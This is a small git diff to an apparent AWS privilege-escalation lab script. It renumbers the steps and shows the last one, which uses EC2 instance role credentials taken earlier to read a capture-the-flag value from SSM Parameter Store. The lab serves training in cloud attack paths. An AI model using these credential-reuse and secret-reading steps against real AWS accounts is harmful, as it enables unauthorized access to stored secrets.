@@ -341,12 +341,10 @@ NEW_IDENTITY=$(aws sts get-caller-identity --query 'Arn' --output text)
 echo "New identity: $NEW_IDENTITY"
 echo -e "${GREEN}✓ Now using extracted EC2 instance role credentials${NC}\n"
 
-# [OBSERVATION] Step 9: Escalation is proven by the CTF flag capture step
-echo -e "${YELLOW}Step 9: Escalation is proven by the CTF flag capture step${NC}"
 echo ""
 
-# [EXPLOIT] Step 10: Capture the CTF flag
-echo -e "${YELLOW}Step 10: Capturing CTF flag from SSM Parameter Store${NC}"
+# [EXPLOIT] Step 9: Capture the CTF flag
+echo -e "${YELLOW}Step 9: Capturing CTF flag from SSM Parameter Store${NC}"
 # Use the extracted EC2 role credentials (already set in the environment)
 FLAG_PARAM_NAME="/pathfinding-labs/flags/ssm-001-to-admin"
 show_attack_cmd "Attacker (now admin)" "aws ssm get-parameter --name $FLAG_PARAM_NAME --query 'Parameter.Value' --output text"
